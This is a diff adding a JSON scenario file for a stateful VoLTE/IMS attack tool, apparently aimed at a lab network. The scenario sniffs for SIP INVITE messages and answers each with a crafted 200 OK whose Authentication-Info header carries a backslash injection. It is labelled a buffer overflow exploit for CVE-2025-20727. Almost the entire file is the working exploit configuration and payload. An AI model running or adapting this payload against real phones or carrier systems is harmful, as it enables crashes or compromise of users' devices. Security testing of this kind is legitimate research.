@@ -1,0 +1,99 @@
+{
+  "mode": "stateful",
+  "metadata": {
+    "name": "Reactive Authentication-Info Buffer Overflow Attack",
+    "version": "2.1",
+    "description": "Intercepts incoming INVITE via sniffer and responds with malicious 200 OK containing crafted Authentication-Info header with backslash injection (CVE-2025-20727 variant).",
+    "cve": "CVE-2025-20727",
+    "attack_type": "Reactive INVITE Interception + Authentication-Info Manipulation"
+  },
+  "context": {
+    "domain": "ims.mnc001.mcc001.3gppnetwork.org",
+    "caller": "222222",
+    "callee": "111111",
+    "pcscf_host": "172.22.0.21",
+    "pcscf_port": 5060,
+    "role": "UAS"
+  },
+  "handlers": {
+    "packet": {
+      "dst_ip": "172.22.0.21",
+      "dst_port": 5060,
+      "transport": "UDP",
+      "listen_interface": "0.0.0.0"
+    },
+    "sniffer": {
+      "enabled": true,
+      "interface": "br-volte",
+      "ports": [4060, 5060, 6060, 6100, 6101, 6102],
+      "filter_src_ip": null,
+      "filter_dst_ip": null
+    },
+    "adb": {
+      "enabled": false,
+      "device_serial": null
+    }
+  },
+  "state_machine": {
+    "initial": "IDLE",
+    "transitions": [
+      {
+        "from": "IDLE",
+        "to": "PROCEEDING",
+        "trigger": "invite_detected",
+        "description": "INVITE detected from sniffer"
+      },
+      {
+        "from": "PROCEEDING",
+        "to": "CONNECTED",
+        "trigger": "response_sent",
+        "description": "Malicious 200 OK response sent successfully"
+      }
+    ]
+  },
+  "triggers": [
+    {
+      "name": "malicious_200_ok_response",
+      "source": "sniff",
+      "on": {
+        "method": "INVITE"
+      },
+      "filter": {},
+      "transition": "invite_detected",
+      "actions": [
+        {
+          "type": "respond",
+          "response_code": 200,
+          "reason": "OK",
+          "use_via": true,
+          "headers": {
+            "P-Preferred-Identity": "<sip:111111@ims.mnc001.mcc001.3gppnetwork.org>",
+            "P-Access-Network-Info": "3GPP-E-UTRAN-FDD;utran-cell-id-3gpp=0010100010019B01",
+            "Contact": "<sip:111111@10.20.20.2:31800;alias=10.20.20.2~31800~2>;+g.3gpp.icsi-ref=\"urn%3Aurn-7%3A3gpp-service.ims.icsi.mmtel\";audio;video;+g.3gpp.mid-call;+g.3gpp.srvcc-alerting",
+            "Supported": "100rel,histinfo,join,norefersub,replaces,timer",
+            "Allow": "INVITE,ACK,OPTIONS,BYE,CANCEL,UPDATE,INFO,PRACK,NOTIFY,MESSAGE,REFER",
+            "Session-Expires": "1800;refresher=uac",
+            "Min-SE": "90",
+            "Require": "timer",
+            "User-Agent": "IM-client/OMA1.0 HW-Rto/V1.0",
+            "Content-Length": "0",
+            "C-Params": "+g.3gpp.icsi-ref=\"urn%3Aurn-7%3A3gpp-service.ims.icsi.mmtel\";audio;video;+g.3gpp.mid-call;+g.3gpp.srvcc-alerting",
+            "Authentication-Info": "qop=auth, rspauth=\"6629fae49393a05397450978507c4ef1\\\", cnonce=\"deadbeef\", nc=00000001"
+          },
+          "delay_ms": 0
+        },
+        {
+          "type": "log",
+          "message": "Malicious 200 OK with Authentication-Info injection sent"
+        }
+      ],
+      "delay_ms": 0
+    }
+  ],
+  "execution": {
+    "type": "reactive",
+    "timeout": 60,
+    "max_triggers": 1,
+    "description": "Listen for INVITE via sniffer and respond with malicious 200 OK"
+  }
+}
